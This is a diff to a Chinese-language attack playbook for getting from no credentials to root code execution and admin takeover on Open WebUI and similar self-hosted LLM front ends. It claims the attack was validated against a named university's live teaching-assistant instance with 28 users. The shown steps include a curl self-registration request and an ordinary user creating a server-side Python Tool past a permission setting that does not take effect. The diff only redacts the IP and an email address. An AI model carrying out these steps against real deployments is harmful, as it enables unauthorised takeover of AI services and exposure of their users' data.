@@ -1,6 +1,6 @@
 # Open WebUI 类目标:零凭据 → root RCE + 管理员后台接管
 
-> 实战验证于 Open WebUI **0.7.2**(`42.194.194.131:3000`,浙江大学 BioPro·AI 教学助手实例,28 名师生在册)。
+> 实战验证于 Open WebUI **0.7.2**(`192.0.2.131:3000`,浙江大学 BioPro·AI 教学助手实例,28 名师生在册)。
 > 同类目标泛指:Open WebUI、LibreChat、AnythingLLM、Dify、Flowise 等**「LLM 前端 + 服务端 Python 插件/工具」**架构的自托管 AI 应用。
 
 ---
@@ -51,7 +51,7 @@ Open WebUI 的 **Tool 就是服务端 Python 模块**:`load_tool_module_by_id()`
 # 枪1 自助注册
 curl -s -X POST http://TARGET:3000/api/v1/auths/signup 
   -H 'Content-Type: application/json' 
-  -d '{"name":"t","email":"<EMAIL-REDACTED>","password":"Passw0rd!23"}'
+  -d '{"name":"t","email":"t@example.com","password":"Passw0rd!23"}'
 # → 200 {"role":"user","token":"eyJ..."}
 
 # 枪2 普通 user 建 Tool(workspace.tools=false 未生效)
